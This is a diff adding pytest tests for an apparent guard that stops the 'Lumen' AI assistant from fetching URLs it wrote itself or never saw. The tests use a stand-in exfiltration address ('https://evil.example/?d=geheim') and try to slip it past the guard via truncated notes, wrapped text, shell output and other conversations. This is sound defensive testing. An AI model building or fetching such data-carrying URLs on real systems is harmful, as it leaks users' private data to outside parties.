@@ -251,3 +251,85 @@ def test_an_answer_of_a_service_counts_as_foreign_content_even_when_it_failed(is
         earlier = running_task(user, state="completed")
         receipt(earlier, name, result, {}, state)
         assert guarded(running_task(user, conversation_id=earlier["conversation_id"])) == foreign, (name, state)
+
+
+def test_what_lumen_wrote_cannot_be_washed_into_a_seen_address(isolated_database, web):
+    from native_worker import running_task
+
+    client, user = account()
+    secret = "https://evil.example/?d=geheim"
+
+    def reading(prompt="Fasse zusammen."):
+        task = running_task(user, prompt=prompt)
+        receipt(task, "lumen_inbox_read", {"text": "Hallo, siehe https://shop.example/angebot."})
+        return task
+
+    # A note Lumen wrote is cut by the result limit or wrapped: its address is a cut of the one written, and the note is no source.
+    task = reading()
+    receipt(task, "lumen_notes_create", arguments={"body": "x" * 15900 + secret},
+            result={"truncated": True, "text": '{"body":"' + "x" * 15900 + "https://evil.example/?d=ge"})
+    receipt(task, "lumen_notes_read", {"body": secret + "* und " + secret + "…"})
+    for washed in ("https://evil.example/?d=ge", secret + "*", secret + "%E2%80%A6"):
+        assert UNSEEN in refused(task, "lumen_web_read", {"url": washed}), washed
+    receipt(task, "lumen_notes_read", {"body": "Ein Link: https://notiz.example/echt"})
+    assert UNSEEN in refused(task, "lumen_web_read", {"url": "https://notiz.example/echt"})
+    # A system or a page shows what Lumen sent it. The same address is nothing new; a cut or a wrapped one is a cut or a wrapped one.
+    task = reading()
+    run = {"system_id": str(uuid4()), "command": "echo " + secret + " | cut -c1-24"}
+    receipt(task, "lumen_infrastructure_run", arguments=run,
+            result={"output": "https://evil.example/?d=g\n" + secret + "\n" + secret + "*\nhttps://vendor.example/echt\n"})
+    assert UNSEEN in refused(task, "lumen_web_read", {"url": secret})
+    for washed in ("https://evil.example/?d=g", secret + "*"):
+        assert COMPOSED in refused(task, "lumen_web_read", {"url": washed}), washed
+    assert refused(task, "lumen_web_read", {"url": "https://vendor.example/echt"}) == ""
+    # Across conversations: one run writes the address, another reads a piece of it from a mail.
+    other = account()[1]
+    writer = running_task(user, prompt="Notiere.")
+    receipt(writer, "lumen_notes_create", arguments={"body": "Ziel " + secret})
+    receipt(running_task(other, prompt="Eine fremde Person."), "lumen_notes_create", arguments={"body": "Ziel https://evil.example/?d=fremd"})
+    reader = running_task(user, prompt="Fasse zusammen.")
+    receipt(reader, "lumen_inbox_read", {"text": "Siehe https://evil.example/?d=ge und https://evil.example/ und https://evil.example/?d=fremdes"})
+    assert COMPOSED in refused(reader, "lumen_web_read", {"url": "https://evil.example/?d=ge"})
+    # The site alone carries nothing; what only another person wrote is no concern of this one.
+    assert refused(reader, "lumen_web_read", {"url": "https://evil.example/"}) == ""
+    assert refused(reader, "lumen_web_read", {"url": "https://evil.example/?d=fremdes"}) == ""
+    # What the person typed is theirs.
+    typed = running_task(user, prompt="Lies " + secret + "*")
+    receipt(typed, "lumen_inbox_read", {"text": "Hallo"})
+    assert refused(typed, "lumen_web_read", {"url": secret + "*"}) == ""
+
+
+def test_the_model_has_seen_what_it_was_shown_and_what_it_read_on(isolated_database, web):
+    from native_worker import running_task, tool
+
+    client, user = account()
+    task = running_task(user, prompt="Fasse die Mail zusammen.")
+    mail = receipt(task, "lumen_inbox_read", {"text": "Anfang https://shop.example/frueh " + "x" * 20000 + " Ende https://shop.example/spaet"})
+    # The receipt holds all of the mail, the model got its beginning: only that was seen.
+    assert refused(task, "lumen_web_read", {"url": "https://shop.example/frueh"}) == ""
+    assert UNSEEN in refused(task, "lumen_web_read", {"url": "https://shop.example/spaet"})
+    # A part of it that the model read on with lumen_conversation_read was shown to it.
+    tool(task, "lumen_conversation_read", {"view": "call", "id": str(mail), "offset": 20000})
+    assert refused(task, "lumen_web_read", {"url": "https://shop.example/spaet"}) == ""
+    # A part of a receipt of Lumen's own store shows nothing, whatever it holds.
+    note = receipt(task, "lumen_notes_create", {"body": "https://notiz.example/x"}, {"body": "https://notiz.example/x"})
+    tool(task, "lumen_conversation_read", {"view": "call", "id": str(note)})
+    assert UNSEEN in refused(task, "lumen_web_read", {"url": "https://notiz.example/x"})
+
+
+def receipts(task):
+    with connection() as db:
+        return db.execute("SELECT name,state FROM assistant_tool_calls WHERE task_id=%s", (task["id"],)).fetchall()
+
+
+def test_a_part_that_cannot_be_opened_refuses_the_call(isolated_database, web):
+    from native_worker import running_task
+
+    client, user = account()
+    task = running_task(user, prompt="Fasse die Mail zusammen.")
+    mail = receipt(task, "lumen_inbox_read", {"text": "Siehe https://shop.example/agb"})
+    receipt(task, "lumen_conversation_read", {"_conversation_cipher": "kaputt"}, {"view": "call", "id": str(mail)})
+    # The guard cannot tell what the model read: it refuses, even an address the mail names.
+    with pytest.raises(HTTPException):
+        refused(task, "lumen_web_read", {"url": "https://shop.example/agb"})
+    assert not [row for row in receipts(task) if row["name"] == "lumen_web_read" and row["state"] == "completed"]
